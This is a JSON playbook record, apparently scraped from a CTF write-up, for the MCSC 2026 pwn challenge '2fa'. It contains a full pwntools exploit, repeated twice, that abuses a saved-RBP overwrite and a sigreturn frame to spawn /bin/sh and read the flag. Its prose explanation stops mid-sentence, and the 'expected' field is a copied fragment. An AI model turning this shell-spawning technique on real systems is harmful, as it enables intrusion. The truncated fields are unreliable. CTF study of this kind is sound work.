@@ -1,0 +1,128 @@
+{
+  "id": "aymanbenayad-mcsc2026-ctf-9a550ca63a65",
+  "technique_id": "TECH-C5FDCD3A57B9657B",
+  "name": "2fa",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "MCSC 2026 CTF",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Description: \"nc HOST PORT\" The file 2fa was provided.",
+  "concept": "Description: \"nc HOST PORT\" The file 2fa was provided.",
+  "objective": "Reproduce the documented solution for 2fa and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Writeup"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "aymanbenayad/MCSC2026-CTF",
+    "url": "https://github.com/aymanbenayad/MCSC2026-CTF/blob/5aa8c46c6475c32779b0983423874246b7aa6ff8/pwn/mfa/solve/README.md",
+    "author": "aymanbenayad",
+    "license": "not stated",
+    "path": "pwn/mfa/solve/README.md",
+    "commit": "5aa8c46c6475c32779b0983423874246b7aa6ff8",
+    "retrieved_at": "2026-11-27T10:14:05.339628+00:00",
+    "content_sha256": "54f6cfc27423c467b1242b278cff3530e7bda75316d66f0f85e021886d392dda",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "f8ca3482c08157c56d6fc9e66470d18ca2d34b817b04d4bc52f9bea4c90aa516",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/aymanbenayad/MCSC2026-CTF/blob/5aa8c46c6475c32779b0983423874246b7aa6ff8/pwn/mfa/solve/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/aymanbenayad/MCSC2026-CTF/blob/5aa8c46c6475c32779b0983423874246b7aa6ff8/pwn/mfa/solve/README.md"
+  ],
+  "source_repository": "aymanbenayad/MCSC2026-CTF",
+  "author": "aymanbenayad",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:14:05.339659+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "2fa",
+      "buffer_overflow",
+      "MCSC 2026 CTF"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "writeup",
+      "phase": "analysis",
+      "title": "Writeup",
+      "action": "In the first phase, there is a 32-byte buffer overflow, but we cannot modify the saved RIP. A check is performed before the function returns, and the overflow is not large enough to reach the saved RIP of the next function. However, we can control the saved RBP (we have a prior stack leak). The interesting part is how the program computes the saved RIP location for the next function: it uses saved_rbp + 8. If we overwrite the saved RBP with saved_rbp - 0x10, then write our target address in the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\ndef start(argv=[], *a, **kw):\n    if args.GDB:  \n        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)\n    elif args.REMOTE:\n        return remote(sys.argv[1], sys.argv[2], *a, **kw)\n    else: \n        return process([exe] + argv, *a, **kw)\n    \ndef send_payload(payload):\n    io.sendline(payload)\n    return io.recvline()\n\ndef bytes_to_int(b: bytes) -> int:\n    return int.from_bytes(b, 'big')\n\ndef unpack_ptr(ptr):\n    if (len(ptr) < 8):\n        ptr += (8 - len(ptr)) * b\"\\x00\"\n    return (u64(ptr))\n\ngdbscript = '''\ninit-pwndbg\nbreak *0x4011fd\nc\n'''.format(**locals())\nexe = './2fa'   #CHANGE ME!!!!!!!!!!!!!!\nelf = context.binary = ELF(exe, checksec=False)\ncontext.log_level = 'warning'\n\nio = start()\nif (args.REMOTE):\n    try:\n        libc = ELF(\"./libc.so.6\", checksec=False)\n    except:\n        libc = ELF(\"/lib/x86_64-linux-gnu/libc.so.6\", checksec=False)\n\nelse:\n    libc = ELF(\"/lib/x86_64-linux-gnu/libc.so.6\", checksec=False)\nlibcrops = ROP(libc)\nrops = ROP(elf)\nformat_string = FmtStr(execute_fmt=send_payload, offset=12) #CHANGE OFFSET!!!!!!!!!!!!!!\n\nio.sendafter(b\":\", 8*b\"A\")\nio.recvuntil(b\"AAAAAAAA\")\nleak = io.recvline().strip()\nsaved_rbp = unpack_ptr(leak)\nprint(hex(saved_rbp))\nvuln = 0x4011ed\nbuf = saved_rbp - 0x218\nleave = 0x401272\nsyscall = 0x401186\nret = 0x401016\n\npayload = flat(\n    0x0,\n    saved_rbp-0x10,\n    0x401362,\n    0x0,\n    b\"\\xed\\x11\\x40\\x00\\x00\\x00\\x00\" #7Bytes\n)\nio.sendafter(b\":\", payload)\nframe = SigreturnFrame()\nframe.rdi = buf+8\nframe.rsi = 0x0\nframe.rdx = 0x0\nframe.rax = 59\nframe.rip = syscall\npayload = flat(\n    b\"AAAAAA\", #sets rax=15\n    2*b\"\\x00\",\n    b\"/bin/sh\\x00\",\n    syscall,\n    bytes(frame),\n)\nio.sendlineafter(b\":\", payload)\npayload = flat(\n    0x0,\n    buf+8,\n    leave\n)\nio.sendlineafter(b\":\", payload)\nio.sendlineafter(b\":\", b\"cat flag.txt\")\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "returns, and the overflow is not large enough to reach the saved RIP of the next function.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "writeup",
+      "phase": "analysis",
+      "title": "Writeup",
+      "action": "In the first phase, there is a 32-byte buffer overflow, but we cannot modify the saved RIP. A check is performed before the function returns, and the overflow is not large enough to reach the saved RIP of the next function. However, we can control the saved RBP (we have a prior stack leak). The interesting part is how the program computes the saved RIP location for the next function: it uses saved_rbp + 8. If we overwrite the saved RBP with saved_rbp - 0x10, then write our target address in the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\ndef start(argv=[], *a, **kw):\n    if args.GDB:  \n        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)\n    elif args.REMOTE:\n        return remote(sys.argv[1], sys.argv[2], *a, **kw)\n    else: \n        return process([exe] + argv, *a, **kw)\n    \ndef send_payload(payload):\n    io.sendline(payload)\n    return io.recvline()\n\ndef bytes_to_int(b: bytes) -> int:\n    return int.from_bytes(b, 'big')\n\ndef unpack_ptr(ptr):\n    if (len(ptr) < 8):\n        ptr += (8 - len(ptr)) * b\"\\x00\"\n    return (u64(ptr))\n\ngdbscript = '''\ninit-pwndbg\nbreak *0x4011fd\nc\n'''.format(**locals())\nexe = './2fa'   #CHANGE ME!!!!!!!!!!!!!!\nelf = context.binary = ELF(exe, checksec=False)\ncontext.log_level = 'warning'\n\nio = start()\nif (args.REMOTE):\n    try:\n        libc = ELF(\"./libc.so.6\", checksec=False)\n    except:\n        libc = ELF(\"/lib/x86_64-linux-gnu/libc.so.6\", checksec=False)\n\nelse:\n    libc = ELF(\"/lib/x86_64-linux-gnu/libc.so.6\", checksec=False)\nlibcrops = ROP(libc)\nrops = ROP(elf)\nformat_string = FmtStr(execute_fmt=send_payload, offset=12) #CHANGE OFFSET!!!!!!!!!!!!!!\n\nio.sendafter(b\":\", 8*b\"A\")\nio.recvuntil(b\"AAAAAAAA\")\nleak = io.recvline().strip()\nsaved_rbp = unpack_ptr(leak)\nprint(hex(saved_rbp))\nvuln = 0x4011ed\nbuf = saved_rbp - 0x218\nleave = 0x401272\nsyscall = 0x401186\nret = 0x401016\n\npayload = flat(\n    0x0,\n    saved_rbp-0x10,\n    0x401362,\n    0x0,\n    b\"\\xed\\x11\\x40\\x00\\x00\\x00\\x00\" #7Bytes\n)\nio.sendafter(b\":\", payload)\nframe = SigreturnFrame()\nframe.rdi = buf+8\nframe.rsi = 0x0\nframe.rdx = 0x0\nframe.rax = 59\nframe.rip = syscall\npayload = flat(\n    b\"AAAAAA\", #sets rax=15\n    2*b\"\\x00\",\n    b\"/bin/sh\\x00\",\n    syscall,\n    bytes(frame),\n)\nio.sendlineafter(b\":\", payload)\npayload = flat(\n    0x0,\n    buf+8,\n    leave\n)\nio.sendlineafter(b\":\", payload)\nio.sendlineafter(b\":\", b\"cat flag.txt\")\nio.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "returns, and the overflow is not large enough to reach the saved RIP of the next function.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:14:06.202996+00:00",
+  "updated_at": "2026-11-27T10:14:06.203010+00:00"
+}
